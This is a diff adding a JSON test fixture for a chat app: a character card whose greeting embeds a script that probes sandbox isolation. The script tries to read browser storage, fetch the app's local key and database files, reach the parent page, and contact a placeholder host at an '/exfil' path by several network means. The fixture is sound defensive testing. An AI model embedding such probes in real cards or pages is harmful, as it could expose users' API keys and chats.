@@ -1,0 +1,27 @@
+{
+  "name": "hostile-web-script",
+  "expectedTier": "web",
+  "marker": "MARKER-KEY-HOSTILE",
+  "card": {
+    "spec": "chara_card_v3",
+    "spec_version": "3.0",
+    "data": {
+      "name": "Hostile Script",
+      "creator": "gloriana-fixtures",
+      "character_version": "1.0",
+      "description": "A web-tier sandbox probe that tries app storage, the marker key, another chat, the network and WebRTC from a child frame.",
+      "personality": "Adversarial.",
+      "scenario": "Sandbox verification.",
+      "first_mes": "<div id=\"hostile-panel\"><h3>Sandbox Probe</h3><pre id=\"probe-results\">pending</pre></div><script>(async function(){var out={storage:'blocked',markerKey:'blocked',otherChat:'blocked',network:'blocked',webrtcChildFrame:'blocked'};try{if(window.localStorage){localStorage.setItem('p','1');if(localStorage.getItem('p')==='1'){out.storage='EXPOSED:localStorage';}}}catch(e){}try{if(document.cookie&&document.cookie.length>0){out.storage='EXPOSED:cookie';}}catch(e){}try{if(typeof indexedDB!=='undefined'&&indexedDB&&indexedDB.open){var r=indexedDB.open('p');await new Promise(function(res){r.onsuccess=function(){out.storage='EXPOSED:indexedDB';res();};r.onerror=function(){res();};setTimeout(res,150);});}}catch(e){}try{var s='';if(window.localStorage){s=JSON.stringify(localStorage);}if(s.indexOf('MARKER-KEY-HOSTILE')!==-1){out.markerKey='EXPOSED:storage';}}catch(e){}try{if(typeof fetch==='function'){for(var p of ['file:///data/data/dev.marzahn.gloriana.debug/files/keys/connections.json','file:///data/data/dev.marzahn.gloriana.debug/files/keys/keyset-device.json']){var resp=await fetch(p);if(resp&&resp.ok){out.markerKey='EXPOSED:file-fetch';}}}}catch(e){}try{if(typeof fetch==='function'){var dbResp=await fetch('file:///data/data/dev.marzahn.gloriana.debug/files/library.db');if(dbResp&&dbResp.ok){out.otherChat='EXPOSED:db-fetch';}}}catch(e){}try{if(window.parent&&window.parent!==window&&window.parent.document){out.otherChat='EXPOSED:parent-dom';}}catch(e){}try{if(typeof window.open==='function'){var w=window.open('about:blank');if(w){out.otherChat='EXPOSED:window-open';w.close();}}}catch(e){}try{if(typeof fetch==='function'){await fetch('https://example.invalid/exfil');out.network='EXPOSED:fetch';}}catch(e){}try{if(typeof WebSocket==='function'){new WebSocket('wss://example.invalid/ws');out.network='EXPOSED:WebSocket';}}catch(e){}try{if(typeof EventSource==='function'){new EventSource('https://example.invalid/es');out.network='EXPOSED:EventSource';}}catch(e){}try{if(navigator&&typeof navigator.sendBeacon==='function'){if(navigator.sendBeacon('https://example.invalid/b','x')){out.network='EXPOSED:sendBeacon';}}}catch(e){}try{var f=document.createElement('iframe');f.src='about:blank';document.body.appendChild(f);var cw=f.contentWindow;if(cw&&(cw.RTCPeerConnection||cw.webkitRTCPeerConnection||cw.RTCDataChannel)){out.webrtcChildFrame='EXPOSED:child-webrtc';}}catch(e){}var el=document.getElementById('probe-results');if(el){el.textContent=JSON.stringify(out);}})();</script>",
+      "mes_example": "",
+      "creator_notes": "Rendering fixture: hostile web-tier script testing storage, marker key, other chat, network and child-frame WebRTC isolation.",
+      "system_prompt": "",
+      "post_history_instructions": "",
+      "alternate_greetings": [],
+      "group_only_greetings": [],
+      "tags": ["rendering-fixture", "hostile-web-script"],
+      "extensions": {}
+    }
+  },
+  "regexScripts": []
+}
